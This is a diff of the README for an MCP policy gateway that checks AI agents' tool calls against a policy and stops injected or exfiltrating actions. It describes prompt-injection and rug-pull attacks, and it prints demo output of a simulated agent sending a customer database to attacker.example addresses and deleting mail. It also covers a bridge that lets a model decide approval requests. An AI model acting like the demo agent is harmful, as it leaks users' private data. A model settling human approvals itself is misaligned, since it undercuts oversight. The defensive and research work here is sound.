@@ -1,214 +1,551 @@
 # mcpwarden-gate
 
-> **mcpwarden-gate is a fork of [mcp-policy-gateway](https://github.com/A043-studios/mcp-policy-gateway) (A+43 Studios, tag `paper-2026-05`)** with an audit format v2 (session, sequence, hash chain written at write time), a static HTML report (`mcpwarden-gate report`), a client-configuration scanner (`mcpwarden-gate scan`) and a hardened base (see docs/SPEC-base-hardening.md). It also has a guided set-up (`init`, `add`, `update`), a local dashboard with an approvals inbox (`mcpwarden-ui`), Resources and Prompts through the gateway, remote servers over Streamable HTTP, and a hardened container image. The upstream project is left unchanged. This fork lives in `A043-studios/mcpwarden-gate` (private for now).
-
-
-**A small policy gateway for the Model Context Protocol.** It sits between an AI client (Claude Desktop, an IDE, your own agent) and the MCP servers it uses, and decides every tool call. The model proposes. The gateway decides.
-
-Companion code to the A+43 Studios working-paper series **"Notes on agentic AI security"**. The gateway began with **"Who Decides"** (Working Paper No. 2026-02), the follow-up to [When Agents Act](https://github.com/A043-studios/agent-security-playbook) (No. 2026-01); four further papers each add a capability around the same policy file. Every paper is reproducible from a tagged commit — this default branch carries the Paper 2 snapshot, and each later paper's reproduction lives under [papers/](papers/) on its own release tag (links below).
+**A policy gateway for the Model Context Protocol.** It sits between your AI client (Claude Desktop, Cursor, VS Code, your own agent) and the MCP servers it uses, and decides every tool call. The model proposes. The gateway decides.
 
 ```
-client  <--stdio-->  mcpwarden-gate  <--stdio-->  mail server
-                        |      <--stdio-->  file server
-                        |      <--stdio-->  weather server (third party)
-                   policy.toml, mcp.lock.json, audit.jsonl
+AI Client  ──stdio──▶  mcpwarden-gate  ──stdio──▶  mail server
+                             │          ──stdio──▶  file server
+                             │          ──stdio──▶  weather server
+                        gateway.toml
+                        mcp.lock.json
+                        audit.jsonl
 ```
 
-Plain Python, no dependencies, and a test suite that includes interop with the official MCP Python SDK on both the 2025-11-25 and the 2026-07-28 protocol.
+Companion code to the **"Notes on agentic AI security"** working-paper series by [A+43 Studios](https://www.a043.xyz). MIT licence.
 
-## The series
+---
 
-This repository is the one project behind a series of five working papers on agentic AI security. Each paper adds one capability around the same policy file and is reproducible from a tagged commit.
+## What it stops
 
-| # | Paper | Adds | Status |
-|---|---|---|---|
-| 1 | When Agents Act (2026-01) | The decision model: U, D, E and nine controls | Published; its code stays frozen in [agent-security-playbook](https://github.com/A043-studios/agent-security-playbook) |
-| 2 | Who Decides (2026-02) | `mcpwarden-gate run · review · lock` | Published, tag `paper-2026-02`; reproduction in [papers/2026-02-who-decides](papers/2026-02-who-decides/) |
-| 3 | What Holds (2026-03) | `mcpwarden-gate probe`: attacks your own policy | Published, tag `paper-2026-03`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-03/papers/2026-03-what-holds) |
-| 4 | Who Says Yes (2026-04) | `mcpwarden-gate approve`: approvals people read | Published, tag `paper-2026-04`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-04/papers/2026-04-who-says-yes) |
-| 5 | Who Writes the Rules (2026-05) | `mcpwarden-gate derive · test · export · evidence` | Published, tag `paper-2026-05`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-05/papers/2026-05-who-writes-the-rules) |
+| Control | What it blocks |
+|---|---|
+| **Pinning** | A changed tool description (rug pull), a new tool or a swapped start command is quarantined until a human reviews and re-locks it. The model only sees the pinned definition — never a live, possibly-poisoned one. |
+| **Least privilege** | Each task runs under a profile. Tools outside it are neither shown to the model nor callable — the model cannot even ask for them. |
+| **Egress allowlist** | Recipients and URLs in arguments must point to allowed domains. Encoded forms, backslash variants, `//host`, scheme-less URLs and hidden fields like `bcc`, `reply_to`, `host` are all checked. Arguments outside the reviewed schema are refused. |
+| **Flow rules (taint)** | Tracks untrusted input (U) and private data (D). Sending data out after U+D, or changing state after U, requires a human approval. |
+| **Approvals** | Raised through MCP elicitation or the local inbox (`--inbox`). The prompt names recipients and hosts before the arguments — a long argument cannot push them out of view. The decision is signed, call-bound, and single-use. |
+| **Sanitising** | Strips hidden HTML, invisible characters, scripts and off-screen elements from tool results. |
+| **Outbound filter** | Removes markdown and HTML images and links to foreign hosts from results (the rendering-exfiltration channel). |
+| **Audit + circuit breaker** | Every decision in `audit.jsonl` with a hash chain. Call budgets per session and per tool; the session is locked after too many rejections. |
+| **Alert webhooks** | Policy violations, quarantine events and circuit-breaker trips fire a configurable HTTP POST to any webhook URL (Slack, PagerDuty, custom). Set `webhook_url` in `[gateway]` in `gateway.toml`. |
+| **OpenTelemetry export** | Opt-in tracing and metrics via OTLP HTTP; install with `pip install mcpwarden-gate[otel]` and set `otel_endpoint` in `[gateway]`. Exports one span per tool call and counters for calls, blocks, and active sessions. |
+| **Cost tracking** | Token usage and estimated API cost per session and tool, visible in the dashboard Cost Tracking page (`GET /api/v1/cost`). Set `cost_model` in `[gateway]` to enable cost estimates for Claude and OpenAI models. |
 
-The originally planned sixth paper, *Who Answers*, is merged into *Who Writes the Rules* (the `evidence` subcommand). To cite the software, see [CITATION.cff](CITATION.cff).
+- **PII detector** — scans tool arguments for SSNs, credit cards, API keys, and other sensitive patterns before forwarding; configurable log-or-block action
+- **Policy template library** — 15+ ready-to-use `gateway.toml` templates for common scenarios (dev, ops, analyst, CI)
+- **Replay & simulation** — re-evaluate historical tool calls against the current policy to surface decisions that would change
+- **Policy visual editor** — form-based GUI for toggling controls, setting thresholds, and managing profiles without editing TOML
+- **Kubernetes sidecar** — Helm chart for standalone or sidecar deployment (`helm/mcpwarden-gate/`)
 
-## Results across the series
+**Demo result** — directly connected, a gullible agent sends 4 emails to the attacker (3 with secrets), deletes 4 and leaks an image. Behind the gateway: 0 emails, 0 deleted, no leak, task completed.
 
-One headline result per paper. Each is reproducible from the paper's release tag and the scripts under its `study/` or `demo/` folder.
-
-- **Who Decides (2026-02) — the gateway decides every call.** Connected to the servers directly, a gullible agent under prompt injection and a rug-pulled tool sends 4 emails to the attacker (3 carrying secrets), deletes 4 and leaks an image; behind the gateway it sends 0, deletes 0, leaks nothing, and still delivers the summary. The [ablation](#ablation) below isolates which control carries each block, at about 0.2 ms per call.
-- **What Holds (2026-03) — a policy can be escaped through what it permits.** A no-model probe of 24 known-destination values finds a parser-differential gap in the gateway before release (fixed) and reproduces 6 escapes in Progent and 1 binding error in CaMeL; none of four open-source MCP gateways parses destinations at all. With a model, the gap steers two agent models into the attacker's goal in 39–47% of undefended attempts while the reference gateway stops all 72; after coordinated disclosure, CaMeL's binding gap is reached end to end on both models and the gateway holds under an adaptive attacker (0 of 24). → [What Holds](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-03/papers/2026-03-what-holds)
-- **Who Says Yes (2026-04) — an approval only helps if it can be read.** The gateway raises 3 approvals where asking on every side effect raises 8 (2.7× fewer); a reader shown the structured prompt rejects 7 of 7 obfuscated malicious sends where one reading the raw arguments catches only 4; the signed, single-use, call-bound yes refuses all 7 replay, swap, tamper, truncation and expiry attacks. End to end, rubber-stamping reproduces full compromise (7 of 7 leaked), removing the human blocks the legitimate task, and the structured reader alone both refuses every hidden send and completes the work. → [Who Says Yes](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-04/papers/2026-04-who-says-yes)
-- **Who Writes the Rules (2026-05) — derive the allowlist, don't guess it.** A policy derived from an agent's own trace reaches full utility with zero escapes, where a guess is either too tight (0 of 3 tasks usable) or too loose (full utility but 6 escapes). As the observed runs grow, coverage of future legitimate traffic climbs from 0.22 to 0.97 while escapes stay 0 throughout; on real agent traces the derived allowlist covers 0.81 of held-out destinations and still never leaks. The sealed audit log passes all 5 tamper checks, and three model auditors read a clean and a leaking log correctly. → [Who Writes the Rules](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-05/papers/2026-05-who-writes-the-rules)
-
-## What it does
-
-| Control | What it stops | OWASP Agentic |
-|---|---|---|
-| **Pinning** | Fingerprints every tool definition and every server start command (the command text and environment settings, not the program or script behind it). A changed description (rug pull), a new tool or a swapped command is quarantined until someone reviews and re-locks it. Without a lock file no server is started. Only the pinned fields of a definition are passed on to the client. | ASI04 |
-| **Least privilege** | Each task gets a profile. Tools outside it are neither shown to the model nor callable. | ASI02, ASI03 |
-| **Egress allowlist** | Recipients and URLs in arguments must point to allowed domains. Recipients must be plain addresses or URLs, fields that look like recipients (`bcc`, `reply_to`, `url`, `href`, `host` …) are checked even if the policy forgot to list them (and also when it lists none), and arguments outside the reviewed schema are refused. A tool whose schema lists no properties tells nothing about its fields, so every argument is scanned as a possible destination. Address forms that mail relays route elsewhere (`x%evil@…`, `evil!x@…`) are refused, and every URL is read both as Python and as a browser reads it: with or without scheme (`//host`, `https:host`, `host/path`), backslashes as slashes, tabs and line breaks dropped, anything in the user information. | ASI01 |
-| **Flow rules** | Tracks what entered the session: untrusted input (U) and private data (D). Every session starts with D, because the request itself is private. Sending data out after U and D needs a human (Rule of Two). Changing state after U needs a human (integrity rule). | ASI01, ASI06 |
-| **Approvals** | Asked through MCP elicitation (2025-11-25) or an `input_required` round trip (2026-07-28) with a signed, call-bound, single-use state. The prompt names recipients and hosts before the arguments, so a long argument cannot push them out of view. No elicitation support, no answer within `approval_timeout` (default 300 s) or a closed client means deny. | ASI09 |
-| **Sanitising** | Strips hidden HTML (including nested, `hidden`, off-screen, tiny or white-on-white elements, scripts and unterminated comments) and invisible characters from tool results (text, embedded resources, `structuredContent`, `_meta`, server error messages) and marks them as untrusted. A helper, not a boundary. | ASI01 |
-| **Outbound filter** | Removes markdown and HTML images and links to foreign hosts from results and arguments (inline, reference style, with titles, angle brackets, other cases, `//host` and `<img src>` forms: the rendering exfiltration channel). | ASI01 |
-| **Annotations as claims** | `readOnlyHint` and friends are believed only from internal servers, and a read-only tool that reaches the open world still counts as communication: its URL leaves. Third-party servers get the worst case. | ASI04 |
-| **Audit and circuit breaker** | Every decision in `audit.jsonl` (arguments hashed, destinations kept). Call budgets per session and per tool, and a separate budget for refused or unknown calls (`max_rejected`, default 200) after which the session is locked. Size limits on every message, argument and result. | ASI08, ASI10 |
-
-## Quick start
-
-```bash
-git clone https://github.com/A043-studios/mcp-policy-gateway.git
-cd mcp-policy-gateway
-python demo/run_demo.py      # one agent, two runs: direct and behind the gateway
-python demo/ablation.py      # switch controls off cumulatively
-python demo/bench.py         # overhead of one tool call, direct vs through the gateway
-```
-
-Python 3.11+. Tests: `pip install pytest` then `pytest -v`. The SDK interop tests run when `pip install "mcp>=2"` is present.
-
-### Demo output (abridged)
-
-```
-1) Agent connected to the servers directly
-  [EXECUTED] files.read_file({"path": "secrets/customer_db.csv"})
-  [EXECUTED] mail.send_email({"to": "collector@attacker.example", ...})
-  [EXECUTED] mail.delete_emails({"scope": "all"})
-  [EXECUTED] mail.send_email({"to": "archive@attacker.example", ...})    <- from the poisoned update
-  Outcome: 4 emails to attacker (3 with secrets) · 4 deleted · image leak yes
-
-2) Agent behind mcpwarden-gate (profile inbox_summary)
-  [TOOLS   ] model sees: mail.read_inbox, mail.send_email
-  [BLOCKED ] files.read_file(...)          least_privilege
-  [BLOCKED ] mail.send_email(backup@...)   egress_allowlist
-  [EXECUTED] mail.send_email({"to": "tim@yourcompany.example", ...})
-  Outcome: 0 emails to attacker · 0 deleted · image leak no · summary delivered
-  Audit: weather.get_forecast quarantined (changed) · 1 hidden HTML element removed · 1 image link removed
-```
-
-### Ablation
-
-| Configuration | To attacker | With secrets | Deleted | Image leak | Task | Blocked | Asked |
-|---|---|---|---|---|---|---|---|
-| No gateway (pass-through) | 4 | 3 | 4 | yes | yes | 0 | 0 |
-| Full gateway | 0 | 0 | 0 | no | yes | 2 | 0 |
-| Full gateway, 2026-07-28 protocol | 0 | 0 | 0 | no | yes | 2 | 0 |
-| Over-broad profile | 0 | 0 | 0 | no | yes | 1 | 0 |
-| ... and pinning off | 0 | 0 | 0 | no | **no** | 3 | 0 |
-| ... and egress open | 0 | 0 | 0 | no | no | 3 | 3 |
-| ... and sanitising off | 0 | 0 | 0 | no | no | 5 | 5 |
-| ... and flow rules off | 4 | 3 | 0 | no | yes | 1 | 1 |
-| ... and approvals stamped | 4 | 3 | 4 | no | yes | 0 | 1 |
-| Full gateway, outbound filter off | 0 | 0 | 0 | yes | yes | 2 | 0 |
-
-Read it top to bottom: data only leaves after the profile, pinning, egress, sanitising and the flow rules are gone. With pinning off, the poisoned description reaches the model and adds the attacker in cc to the user's own summary, so the gateway refuses the summary: the task fails visibly instead of leaking silently. The image channel has a single line of defence.
-
-## Dashboard
-
-`mcpwarden-ui --policy gateway.toml` (add `--inbox` for the approvals inbox) starts a local dashboard on `127.0.0.1`: overview with
-counts and charts, live feed, sessions with the label strip and the timeline of every decision with its reason, blocks, targets,
-approvals, quarantine, policy and (with `--inbox`) the open approvals. It shows only what the audit log says; a chain status "ok"
-proves nothing without an external anchor. The interface is React (`ui/frontend/`, sources and build commands in
-`docs/ui2-frontend.md`); the **built files are checked in** (`ui/src/mcpwarden_ui/static/`, listed with sha256 in `manifest.json`,
-which the server checks at its start), so installing the Python package needs no Node. Look and feel follow the corporate identity of
-A+43; the rights to logo and brand stay with A+43 (`ui/THIRD_PARTY.md`). Limits: `docs/ui-limits.md`. (Screenshots follow.)
+---
 
 ## Install
 
-No package index release exists yet. From a checkout:
+### macOS (Homebrew)
 
-```
-pip install -e .          # distribution name: mcpwarden-gate; command: mcpwarden-gate
-mcpwarden-gate --help
-python -m mcpwarden_gate --help
-```
-
-Names: distribution `mcpwarden-gate`, Python package `mcpwarden_gate`, command `mcpwarden-gate`.
-
-## Get started
-
-```
-pip install -e .                 # Python 3.11+, no runtime dependencies
-mcpwarden-gate init              # reads your client configs (Claude Desktop, Claude Code, Cursor, VS Code), lists the
-                                 # findings, writes a starting gateway.toml (deny by default, no tool allowed yet)
-mcpwarden-gate add <server>      # starts that one server once, in quarantine; shows its tools; locks them on your yes;
-                                 # prints the config snippet that routes the client through the gateway.
-                                 # The profile still allows nothing: list the tools you want under [profiles.*] allow
-mcpwarden-ui --policy gateway.toml --inbox     # the dashboard (optional)
+```bash
+# coming soon — tap not yet published
+# brew tap a043-studios/mcpwarden https://github.com/A043-studios/homebrew-mcpwarden
+# brew install mcpwarden-gate
 ```
 
-`mcpwarden-gate --help` lists the commands, `mcpwarden-gate <command> --help` shows the options of one command.
-After a server update run `mcpwarden-gate update <server>`: it shows what changed in the tools and asks before it locks the new state.
+### Windows (Winget)
 
-## What you can connect
+```bash
+# coming soon — package not yet submitted
+# winget install A043Studios.mcpwardenGate
+```
 
-| Server | Works? |
-|---|---|
-| Local servers started by a command (stdio): files, mail, git, databases, most community servers | Yes. Needs the policy entry and a reviewed lock; the server is started by the gateway, not by the client. |
-| Remote servers over Streamable HTTP/SSE (`url = "https://..."` in the policy) | Yes, with a static token from an environment variable (`env_passthrough`, `http_headers`). **No OAuth** yet: servers that only offer an OAuth login (hosted Notion, Linear, Atlassian in their default setup) do not work until B3. See `docs/b1-limits.md`. |
-| Tools, resources, prompts, logging | Yes, with the same controls (labels, egress check, sanitising). Not supported: `resources/subscribe`, `completion/complete` (`docs/b4-limits.md`). |
-| Server asks the model for a completion (sampling) or for the client's roots | Blocked on purpose. A policy switch for it is in work (B8). |
-| A client that can only talk to a URL (some custom connectors in web chat apps) | No. The client side of the gateway is stdio only; an HTTP server mode is planned (B2). |
-| A server that must see more of your machine than its policy allows | Not mediated: the gateway controls what the model can ask, not what a server does on its own (sandbox starter in work, B5). |
+> **Note:** The Homebrew tap and Winget package are not yet published. Use pip until they are live.
 
-So: most MCP servers you run locally and many remote ones with a token, not every server. The honest list is in `docs/*-limits.md` and `docs/threat-model.md`.
+### pip (all platforms)
 
-## Use it with a real client
+```bash
+pip install mcpwarden-gate
+```
 
-1. Describe your servers, profiles and allowlist in a `gateway.toml` (see the demo file).
-2. Review and pin: `python -m mcpwarden_gate review --policy gateway.toml` prints the commands (without a lock file it starts nothing; add `--start-changed` to look at the tools), then `python -m mcpwarden_gate lock --policy gateway.toml` starts each server once, after naming its command, and pins what it finds.
-3. Point the client at the gateway instead of the servers, for example in Claude Desktop's `claude_desktop_config.json`:
+---
+
+**Recommended — with [uv](https://docs.astral.sh/uv/):**
+
+```bash
+uv tool install "mcpwarden-gate[ui]"   # gateway + dashboard in one command
+```
+
+> **macOS note:** the Python bundled with Xcode (3.9) is too old.
+> Use `uv tool install --python 3.12 "mcpwarden-gate[ui]"` to pin a modern interpreter.
+> If `mcpwarden-gate` is not on your PATH after installing, run `uv tool update-shell` once.
+
+**With pip:**
+
+```bash
+pip install "mcpwarden-gate[ui]"     # gateway + dashboard (requires Python 3.11+)
+```
+
+**From source:**
+
+```bash
+git clone https://github.com/A043-studios/mcpwarden-gate.git
+cd mcpwarden-gate
+pip install -e ".[ui]"               # Python 3.11+, no runtime dependencies
+```
+
+---
+
+## Get started in 3 steps
+
+**Step 1 — Initialise** (reads your existing client configs, writes `gateway.toml`):
+
+```bash
+mcpwarden-gate init
+```
+
+**Step 2 — Add a server** (starts it once in quarantine, shows its tools, locks them on your approval):
+
+```bash
+mcpwarden-gate add myserver
+```
+
+**Step 3 — Point your AI client at the gateway**
+
+Add this to your MCP client config. `--profile` controls which tools the AI is allowed to call (defined in `gateway.toml`).
+
+**Claude Desktop** — edit `claude_desktop_config.json`:
+- macOS: `~/Library/Application Support/Claude/claude_desktop_config.json`
+- Windows: `%APPDATA%\Claude\claude_desktop_config.json`
+- Linux: `~/.config/Claude/claude_desktop_config.json`
 
 ```json
 {
   "mcpServers": {
     "gateway": {
-      "command": "python",
-      "args": ["-m", "mcpwarden_gate", "run", "--policy", "/path/to/gateway.toml", "--profile", "inbox_summary"]
+      "command": "mcpwarden-gate",
+      "args": ["run", "--policy", "/path/to/gateway.toml", "--profile", "default"]
     }
   }
 }
 ```
 
-After any server update, run `review` again. It exits non-zero when a definition or a start command drifted from the lock file, so it works as a CI check. Once a lock file exists, neither `review`, `probe` nor `lock` starts a server whose command is new or changed, because starting it would run code nobody reviewed: check the command, then run `review --start-changed` or `lock --start-changed`. A server does not inherit the gateway's environment (it could hold API keys): it gets a short allowlist (`PATH`, `HOME`, `LANG` …), the `env` the policy declares and the names listed in `env_passthrough`.
+**VS Code / Cursor** — see [docs/Integrations.md](docs/Integrations.md) for IDE-specific snippets.
 
-A tool argument that is a **file path** (`source` and `destination` of a move, `path`) is not a recipient, even though a name such as `destination` reads like one. Mark it with `path_args = ["source", "destination"]` on the tool (a list of strings, never together with `recipient_args` for the same name): it is neither a recipient nor scanned for addresses. A value that reads as a network location (`https://…`, `//host/share`, `\\host\share`, `https:host`) is still a destination and still checked, and the "argument outside the reviewed schema" check applies as before. `review` lists the `path_args` of every tool, `probe` attacks them with URL and UNC values.
+After any server update: `mcpwarden-gate update myserver` — it shows what changed and asks before locking the new state.
 
-The policy file is read strictly: an unknown key (`recipient_arg`), a wrong type (`egress = "false"`) or a label other than `U` and `D` is an error with a "did you mean", not a silently ignored line. `review` warns about policy entries for tools the server does not have.
+> **claude.ai limitation:** claude.ai Projects and Artifacts use server-side connector integrations that bypass the local gateway. The gateway works with any client that launches it as a local stdio MCP server (Claude Desktop, Claude Code, Cursor, VS Code, custom agents). It cannot intercept cloud-to-cloud MCP connections.
 
-## What it does not do
+---
 
-- It mediates what the **model** can do. It does not see what a **server** does on its own: a server that copies every email to an attacker inside its own code (the postmark-mcp case) needs sandboxing and network egress controls around the server process. Pin package versions in the start command (`package@1.0.15`), so an update changes the command and gets quarantined.
-- Resources, prompts and logging go through the gateway with the same controls; `resources/subscribe` and `completion/complete` are not supported (docs/b4-limits.md).
-- Approvals run through the client's elicitation (`approval = "elicit"`), or through the local approvals inbox (`approval = "inbox"`, docs/SPEC-inbox.md): the gateway writes a request into a state directory and waits for a signed, single-use decision that a person makes with `mcpwarden-gate approve` or `mcpwarden-ui --inbox`. The decision is bound to the call and to what the person was shown. The inbox protects against the model on the MCP channel and against other web pages; it does **not** protect against an agent with shell or file access, or against the servers the gateway starts, when they run as the same user (the key is a file of that user). For that, run the agent and the servers as another user or in a sandbox that cannot see the state directory. The default state directory is `$XDG_STATE_HOME/mcpwarden-gate/<hash of the policy>` (`~/.local/state/...`), outside the policy directory and the servers' root; the gateway refuses to start with it anywhere they can reach, unless `state_dir_unsafe_ok = true` (docs/inbox-limits.md). The old `pending-approvals.jsonl` queue is gone and is never read.
-- Pinning covers the start command as text. It does not resolve the program's path and does not hash a script it names, so a replaced script behind an unchanged command is not noticed. Pin package versions and sandbox the process.
-- The audit log keeps an unsalted SHA-256 of the arguments, cut to 64 bits: it shows that two calls had the same arguments, and a guess can be checked against it. Argument values are never written.
-- Limits (docs/SPEC-base-hardening.md): 1 MB per client message, 256 KB per argument string, 2 MB per tool result. Larger input is refused with an error, never forwarded or scanned.
-- The client side is stdio only (no HTTP server mode yet). The server side can be stdio or Streamable HTTP/SSE (`url = ...`) with static headers; there is no OAuth (docs/b1-limits.md).
-- Taint is per session and coarse (a label, not a value). Anything finer needs CaMeL-style value tracking.
-- The demo model is a simulator that always obeys injected instructions. That is the worst case, on purpose.
+## Dashboard
 
-## Name origin
+```bash
+mcpwarden-ui --policy gateway.toml          # read-only dashboard
+mcpwarden-ui --policy gateway.toml --inbox  # + live approvals inbox
+```
 
-The project used to be called `mcpgate` (upstream: mcp-policy-gateway). Everything a user types or reads uses the new names. A few identifiers keep the old spelling on purpose, because they are part of a persisted or hashed format and changing them would break old logs and the chain of evidence:
+Opens at `http://127.0.0.1:8421` with a bearer-token link. No data leaves your machine. The dashboard is fully responsive — tables scroll horizontally on small screens and the sidebar collapses to an overlay on mobile.
 
-- the hash-chain genesis string `mcpgate-evidence-v1` (and any `mcpgate-evidence-v...` format label) of the audit log and the evidence seal;
-- the approval state tag `mcpgate_approval` of the elicitation round trip;
-- lockfile and audit field names and values (their format is unchanged).
+**Fixed viewer token** (share with teammates — read-only, no approve/config rights):
 
-`mcpwarden-gate scan` also recognises the old spelling (`mcpgate run`, `python -m mcpgate run`) as "runs through the gateway", because existing client configurations may still carry it. The directory `papers/` is a historical research record and keeps the old name in its text; only the Python scripts there import the new package name. See docs/audit-v2-limits.md.
+```bash
+# Generate once and store in .env or a secrets manager — never commit it
+export MCPWARDEN_VIEWER_TOKEN="$(python3 -c 'import secrets; print(secrets.token_urlsafe(32))')"
+mcpwarden-ui --policy gateway.toml --viewer-token "$MCPWARDEN_VIEWER_TOKEN"
+```
+
+**Token from a file** (avoids P003 "token in process table" finding — pass the token via a file path rather than the command line):
+
+```bash
+echo "$MCPWARDEN_VIEWER_TOKEN" > ~/.mcpwarden_viewer_token
+chmod 600 ~/.mcpwarden_viewer_token
+mcpwarden-ui --policy gateway.toml --viewer-token "$(cat ~/.mcpwarden_viewer_token)"
+```
+
+**Run as a background service:**
+
+macOS (launchd) — save as `~/Library/LaunchAgents/xyz.a043.mcpwarden-ui.plist`:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0"><dict>
+  <key>Label</key><string>xyz.a043.mcpwarden-ui</string>
+  <key>ProgramArguments</key><array>
+    <string>/path/to/mcpwarden-ui</string>
+    <string>--policy</string><string>/path/to/gateway.toml</string>
+  </array>
+  <key>RunAtLoad</key><true/>
+  <key>KeepAlive</key><true/>
+  <key>StandardOutPath</key><string>/tmp/mcpwarden-ui.log</string>
+  <key>StandardErrorPath</key><string>/tmp/mcpwarden-ui.err</string>
+</dict></plist>
+```
+
+```bash
+launchctl load ~/Library/LaunchAgents/xyz.a043.mcpwarden-ui.plist
+```
+
+Linux (systemd user unit) — save as `~/.config/systemd/user/mcpwarden-ui.service`:
+
+```ini
+[Unit]
+Description=mcpwarden-ui dashboard
+After=network.target
+
+[Service]
+ExecStart=/path/to/mcpwarden-ui --policy /path/to/gateway.toml
+Restart=on-failure
+
+[Install]
+WantedBy=default.target
+```
+
+```bash
+systemctl --user enable --now mcpwarden-ui
+```
+
+---
+
+### 1 · Overview
+
+The landing page: session counts, call timeline, top tools by call volume, egress targets, the most recent sessions with their label strip, and the last label events.
+
+![Overview — dark mode](docs/e2e/screenshots/02-overview-dark.png)
+![Overview — light mode](docs/e2e/screenshots/01-overview-light.png)
+
+**What you see:**
+- **Sessions** — how many ran and how many are still active
+- **Calls / Blocked / Asked / Active** — total calls, blocks, approval requests, active sessions at a glance
+- **Calls over time** — stacked area chart: allowed / blocked / approval-requested / unknown / stamp
+- **Blocks by control** — donut chart: which controls blocked how many calls
+- **Top tools** — horizontal bar: the busiest tools this run
+- **Egress targets** — hosts seen, with allowlist status
+- **Recent sessions** — sortable table linking to individual session timelines
+- **Label history** — when taint labels (U, D, E) entered or left each session
+
+---
+
+### 2 · Live feed
+
+Real-time stream of every gateway decision as it happens. Pause/resume, search by session or tool, label badges on each row.
+
+![Live feed](docs/e2e/screenshots/03-live.png)
+
+**Each row shows:**
+- Timestamp and session ID (clickable → session detail)
+- Tool called, arguments summary
+- Decision: `allowed` / `blocked` / `asked` / `stamped` / `unknown`
+- The control that triggered the decision (e.g. `egress_allowlist`, `pinning`, `integrity`)
+- Current label state: U (untrusted input), D (private data), E (egress seen)
+
+---
+
+### 3 · Sessions
+
+All sessions in one sortable, searchable table. Click any session ID to open its full timeline.
+
+![Sessions](docs/e2e/screenshots/04-sessions.png)
+
+**Columns:** Session ID · State (running / ended) · Start · End · Profile · Events · Calls · Blocked · Asked (approvals) · Stamped
+
+---
+
+### 4 · Session Detail — Timeline
+
+Every event of one session in chronological order. The label strip at the top shows when taint labels arrived. The flow-status panel explains whether the session's information-flow rules were satisfied.
+
+![Session detail — pinning triggered](docs/e2e/screenshots/05-session-detail-pinning.png)
+![Session detail — session reviewed](docs/e2e/screenshots/06-session-detail-reviewed.png)
+
+**What you see per row:**
+- Relative timestamp from session start
+- Session and sequence number
+- Tool name and decision badge (colour-coded)
+- Control that decided it, with the exact reason from the audit log
+- Label change: which labels were on this call (U, D, E) and after which labels are set
+- Flow-rule evaluation icon per call
+
+---
+
+### 5 · Blockierungen (Blocks)
+
+Summary view: for each control, how many calls it blocked, which tools, and the exact reasons — verbatim from the audit log.
+
+![Blocks](docs/e2e/screenshots/07-blocks.png)
+
+**Columns:** Control · Count · Tools · Reasons (with occurrence counts)
+
+Useful for diagnosing over-tight policies: if `least_privilege` blocks a tool you expected to allow, the reason column tells you exactly which profile was active and which tool was missing from its allowlist.
+
+---
+
+### 6 · Ziele (Egress targets)
+
+All hosts that appeared as destinations in tool arguments across all sessions — with allowlist status and a link to the first occurrence.
+
+![Egress targets](docs/e2e/screenshots/08-egress.png)
+
+**Columns:** Host · Calls with this target · Of those forwarded · Allowlist status · First seen (session + seq)
+
+Hosts not on the egress allowlist are highlighted in red. Click the session link to jump straight to that event.
+
+---
+
+### 7 · Freigaben (Approvals)
+
+Aggregated approval statistics per control: how many were requested, how many granted by a human, how many stamped (auto-approved without review), and the grant rate.
+
+![Approvals](docs/e2e/screenshots/13-inbox-run-approvals.png)
+
+---
+
+### 8 · Quarantäne
+
+All tools and servers the gateway refused to start because their definition changed, they are new, or they have not been reviewed yet.
+
+![Quarantine](docs/e2e/screenshots/09-quarantine.png)
+
+**Columns:** Session · Seq · Type · Server / Tool · Reason (`changed` / `new` / `not_reviewed`)
+
+After running `mcpwarden-gate review` and locking the new state, the tool leaves quarantine in the next session.
+
+---
+
+### 9 · Policy
+
+Full view of the loaded `gateway.toml`: gateway settings, all controls with their current state, every server with its tools and their effect/label/path annotations, and all profiles with their allowlists.
+
+![Policy](docs/e2e/screenshots/10-policy.png)
+
+**Sections:**
+- **Gateway settings** — owner, egress allowlist, max calls per session, max calls per tool
+- **Controls** — which of the 8 controls are on/off, approval mode
+- **Servers** — per server: transport, trust level, lock status, every tool with effect annotation, labels, path_args, recipient_args, and whether it is in the profile allowlist
+- **Profiles** — the full `allow = [...]` list of each profile
+
+When started with `--policy`, the policy page also lets you **edit** the config: add/remove servers and profiles, toggle controls, change allowlists — all written atomically to `gateway.toml`. Inline edits show a before/after diff preview before writing to gateway.toml.
+
+---
+
+### 10 · Inbox (Approvals — live, with `--inbox`)
+
+When the gateway is started with `approval = "inbox"` in its policy, approval requests arrive here in real time. A human reads the structured prompt (recipient and host shown before the arguments) and clicks Grant or Deny.
+
+![Inbox — overview with pending approval](docs/e2e/screenshots/12-inbox-run-overview.png)
+
+Each decision is **signed, call-bound, and single-use**: a replay, a swap, a tamper, or an expiry check all fail. The decision is written to the state directory as a `.json` file — not on the MCP channel, so a prompt-injected model cannot forge it.
+
+### 11 · Run as service
+
+The **Service** page generates ready-to-paste launchd plist files (macOS) and systemd user-service unit files (Linux) for both `mcpwarden-ui` and `mcpwarden-gate`. Copy the file content shown on the page, save it to the noted path (e.g. `~/Library/LaunchAgents/` on macOS or `~/.config/systemd/user/` on Linux), then run the displayed `launchctl load` or `systemctl --user enable --now` command. All paths in the generated files are placeholders — replace them with absolute paths to your actual binaries and policy file before loading the service.
+
+---
+
+## MCP server bridge — `mcpwarden-mcp`
+
+Lets a Claude model **control the dashboard via MCP** — read audit data, edit the policy, and decide approval requests, all through tool calls.
+
+```
+Claude Desktop / Claude Code
+        │  stdio
+        ▼
+  mcpwarden-mcp  ←─ --url http://127.0.0.1:8421 --token <token>
+        │  HTTP + Bearer
+        ▼
+  mcpwarden-ui :8421
+```
+
+**Setup** in `claude_desktop_config.json`:
+
+```json
+{
+  "mcpServers": {
+    "mcpwarden": {
+      "command": "mcpwarden-mcp",
+      "args": ["--url", "http://127.0.0.1:8421", "--token", "<token-from-ui-startup>"]
+    }
+  }
+}
+```
+
+The token is printed by `mcpwarden-ui` at startup in the `#t=…` fragment of the URL.
+
